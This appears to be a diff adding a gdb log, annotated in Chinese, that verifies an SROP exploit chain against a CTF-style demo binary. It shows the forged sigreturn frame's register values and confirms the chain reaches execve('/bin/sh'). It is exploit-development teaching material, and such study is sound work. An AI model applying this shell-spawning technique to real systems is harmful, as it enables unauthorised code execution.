@@ -1,0 +1,44 @@
+==============================================================================
+ SROP 利用链 gdb 实证  date=2026-12-10 20:33:37 CST
+ 题目: src/SROP/srop   (No PIE, .text 固定从 0x400000 起)
+ 断点: *0x401176 = gadget_syscall_ret (syscall; ret)
+==============================================================================
+$ SROP_DUMP=/tmp/srop_payload.bin python3 src/exp/dump_payload.py
+payload 已写入 /tmp/srop_payload.bin，共 368 字节
+
+$ gdb -q -batch -x src/exp/srop_frame.gdb ./src/SROP/srop
+Breakpoint 1 at 0x401176
+[Thread debugging using libthread_db enabled]
+Using host libthread_db library "/lib/x86_64-linux-gnu/libthread_db.so.1".
+==============================================
+ SROP demo: return to rt_sigreturn and win :)
+==============================================
+Tell me your name:
+bye~
+
+Breakpoint 1, 0x0000000000401176 in gadget_syscall_ret ()
+=== 第 1 次命中 syscall@0x401176：即将触发 rt_sigreturn(15) ===
+rax = 15 (期望 15), rip = 0x401176, rsp = 0x7fffffffe0e0
+rsp 指向伪造的 rt_sigframe（ucontext 起始处）；前 8 个 qword：
+0x7fffffffe0e0:	0x0000000000000000	0x0000000000000000
+0x7fffffffe0f0:	0x0000000000000000	0x0000000000000000
+0x7fffffffe100:	0x0000000000000000	0x0000000000000000
+0x7fffffffe110:	0x0000000000000000	0x0000000000000000
+按 pwntools SigreturnFrame 偏移核对关键字段：
+  frame+0x068 rdi     = 0x0000000000404040  (期望 0x404040, 指向 "/bin/sh")
+  frame+0x070 rsi     = 0x0000000000000000  (期望 0)
+  frame+0x088 rdx     = 0x0000000000000000  (期望 0)
+  frame+0x090 rax     = 0x000000000000003b  (期望 59 = execve)
+  frame+0x0a0 rsp     = 0x0000000000000000
+  frame+0x0a8 rip     = 0x0000000000401176  (期望 0x401176 = syscall; ret)
+  frame+0x0b0 eflags  = 0x0000000000000000
+"/bin/sh" 内容核对：
+  0x404040 = "/bin/sh"
+=== continue：等内核 sigreturn 恢复上下文后执行 execve ===
+
+Breakpoint 1, 0x0000000000401176 in gadget_syscall_ret ()
+=== 第 2 次命中 syscall@0x401176：即将执行 execve("/bin/sh",0,0) ===
+rax = 59 (期望 59 = execve), rdi = 0x0000000000404040, rsi = 0x0, rdx = 0x0
+rdi 指向："/bin/sh"
+结论：sigreturn 成功恢复了伪造的上下文，rax/rdi/rsi/rdx 均按 frame 设置生效。
+==============================================================================
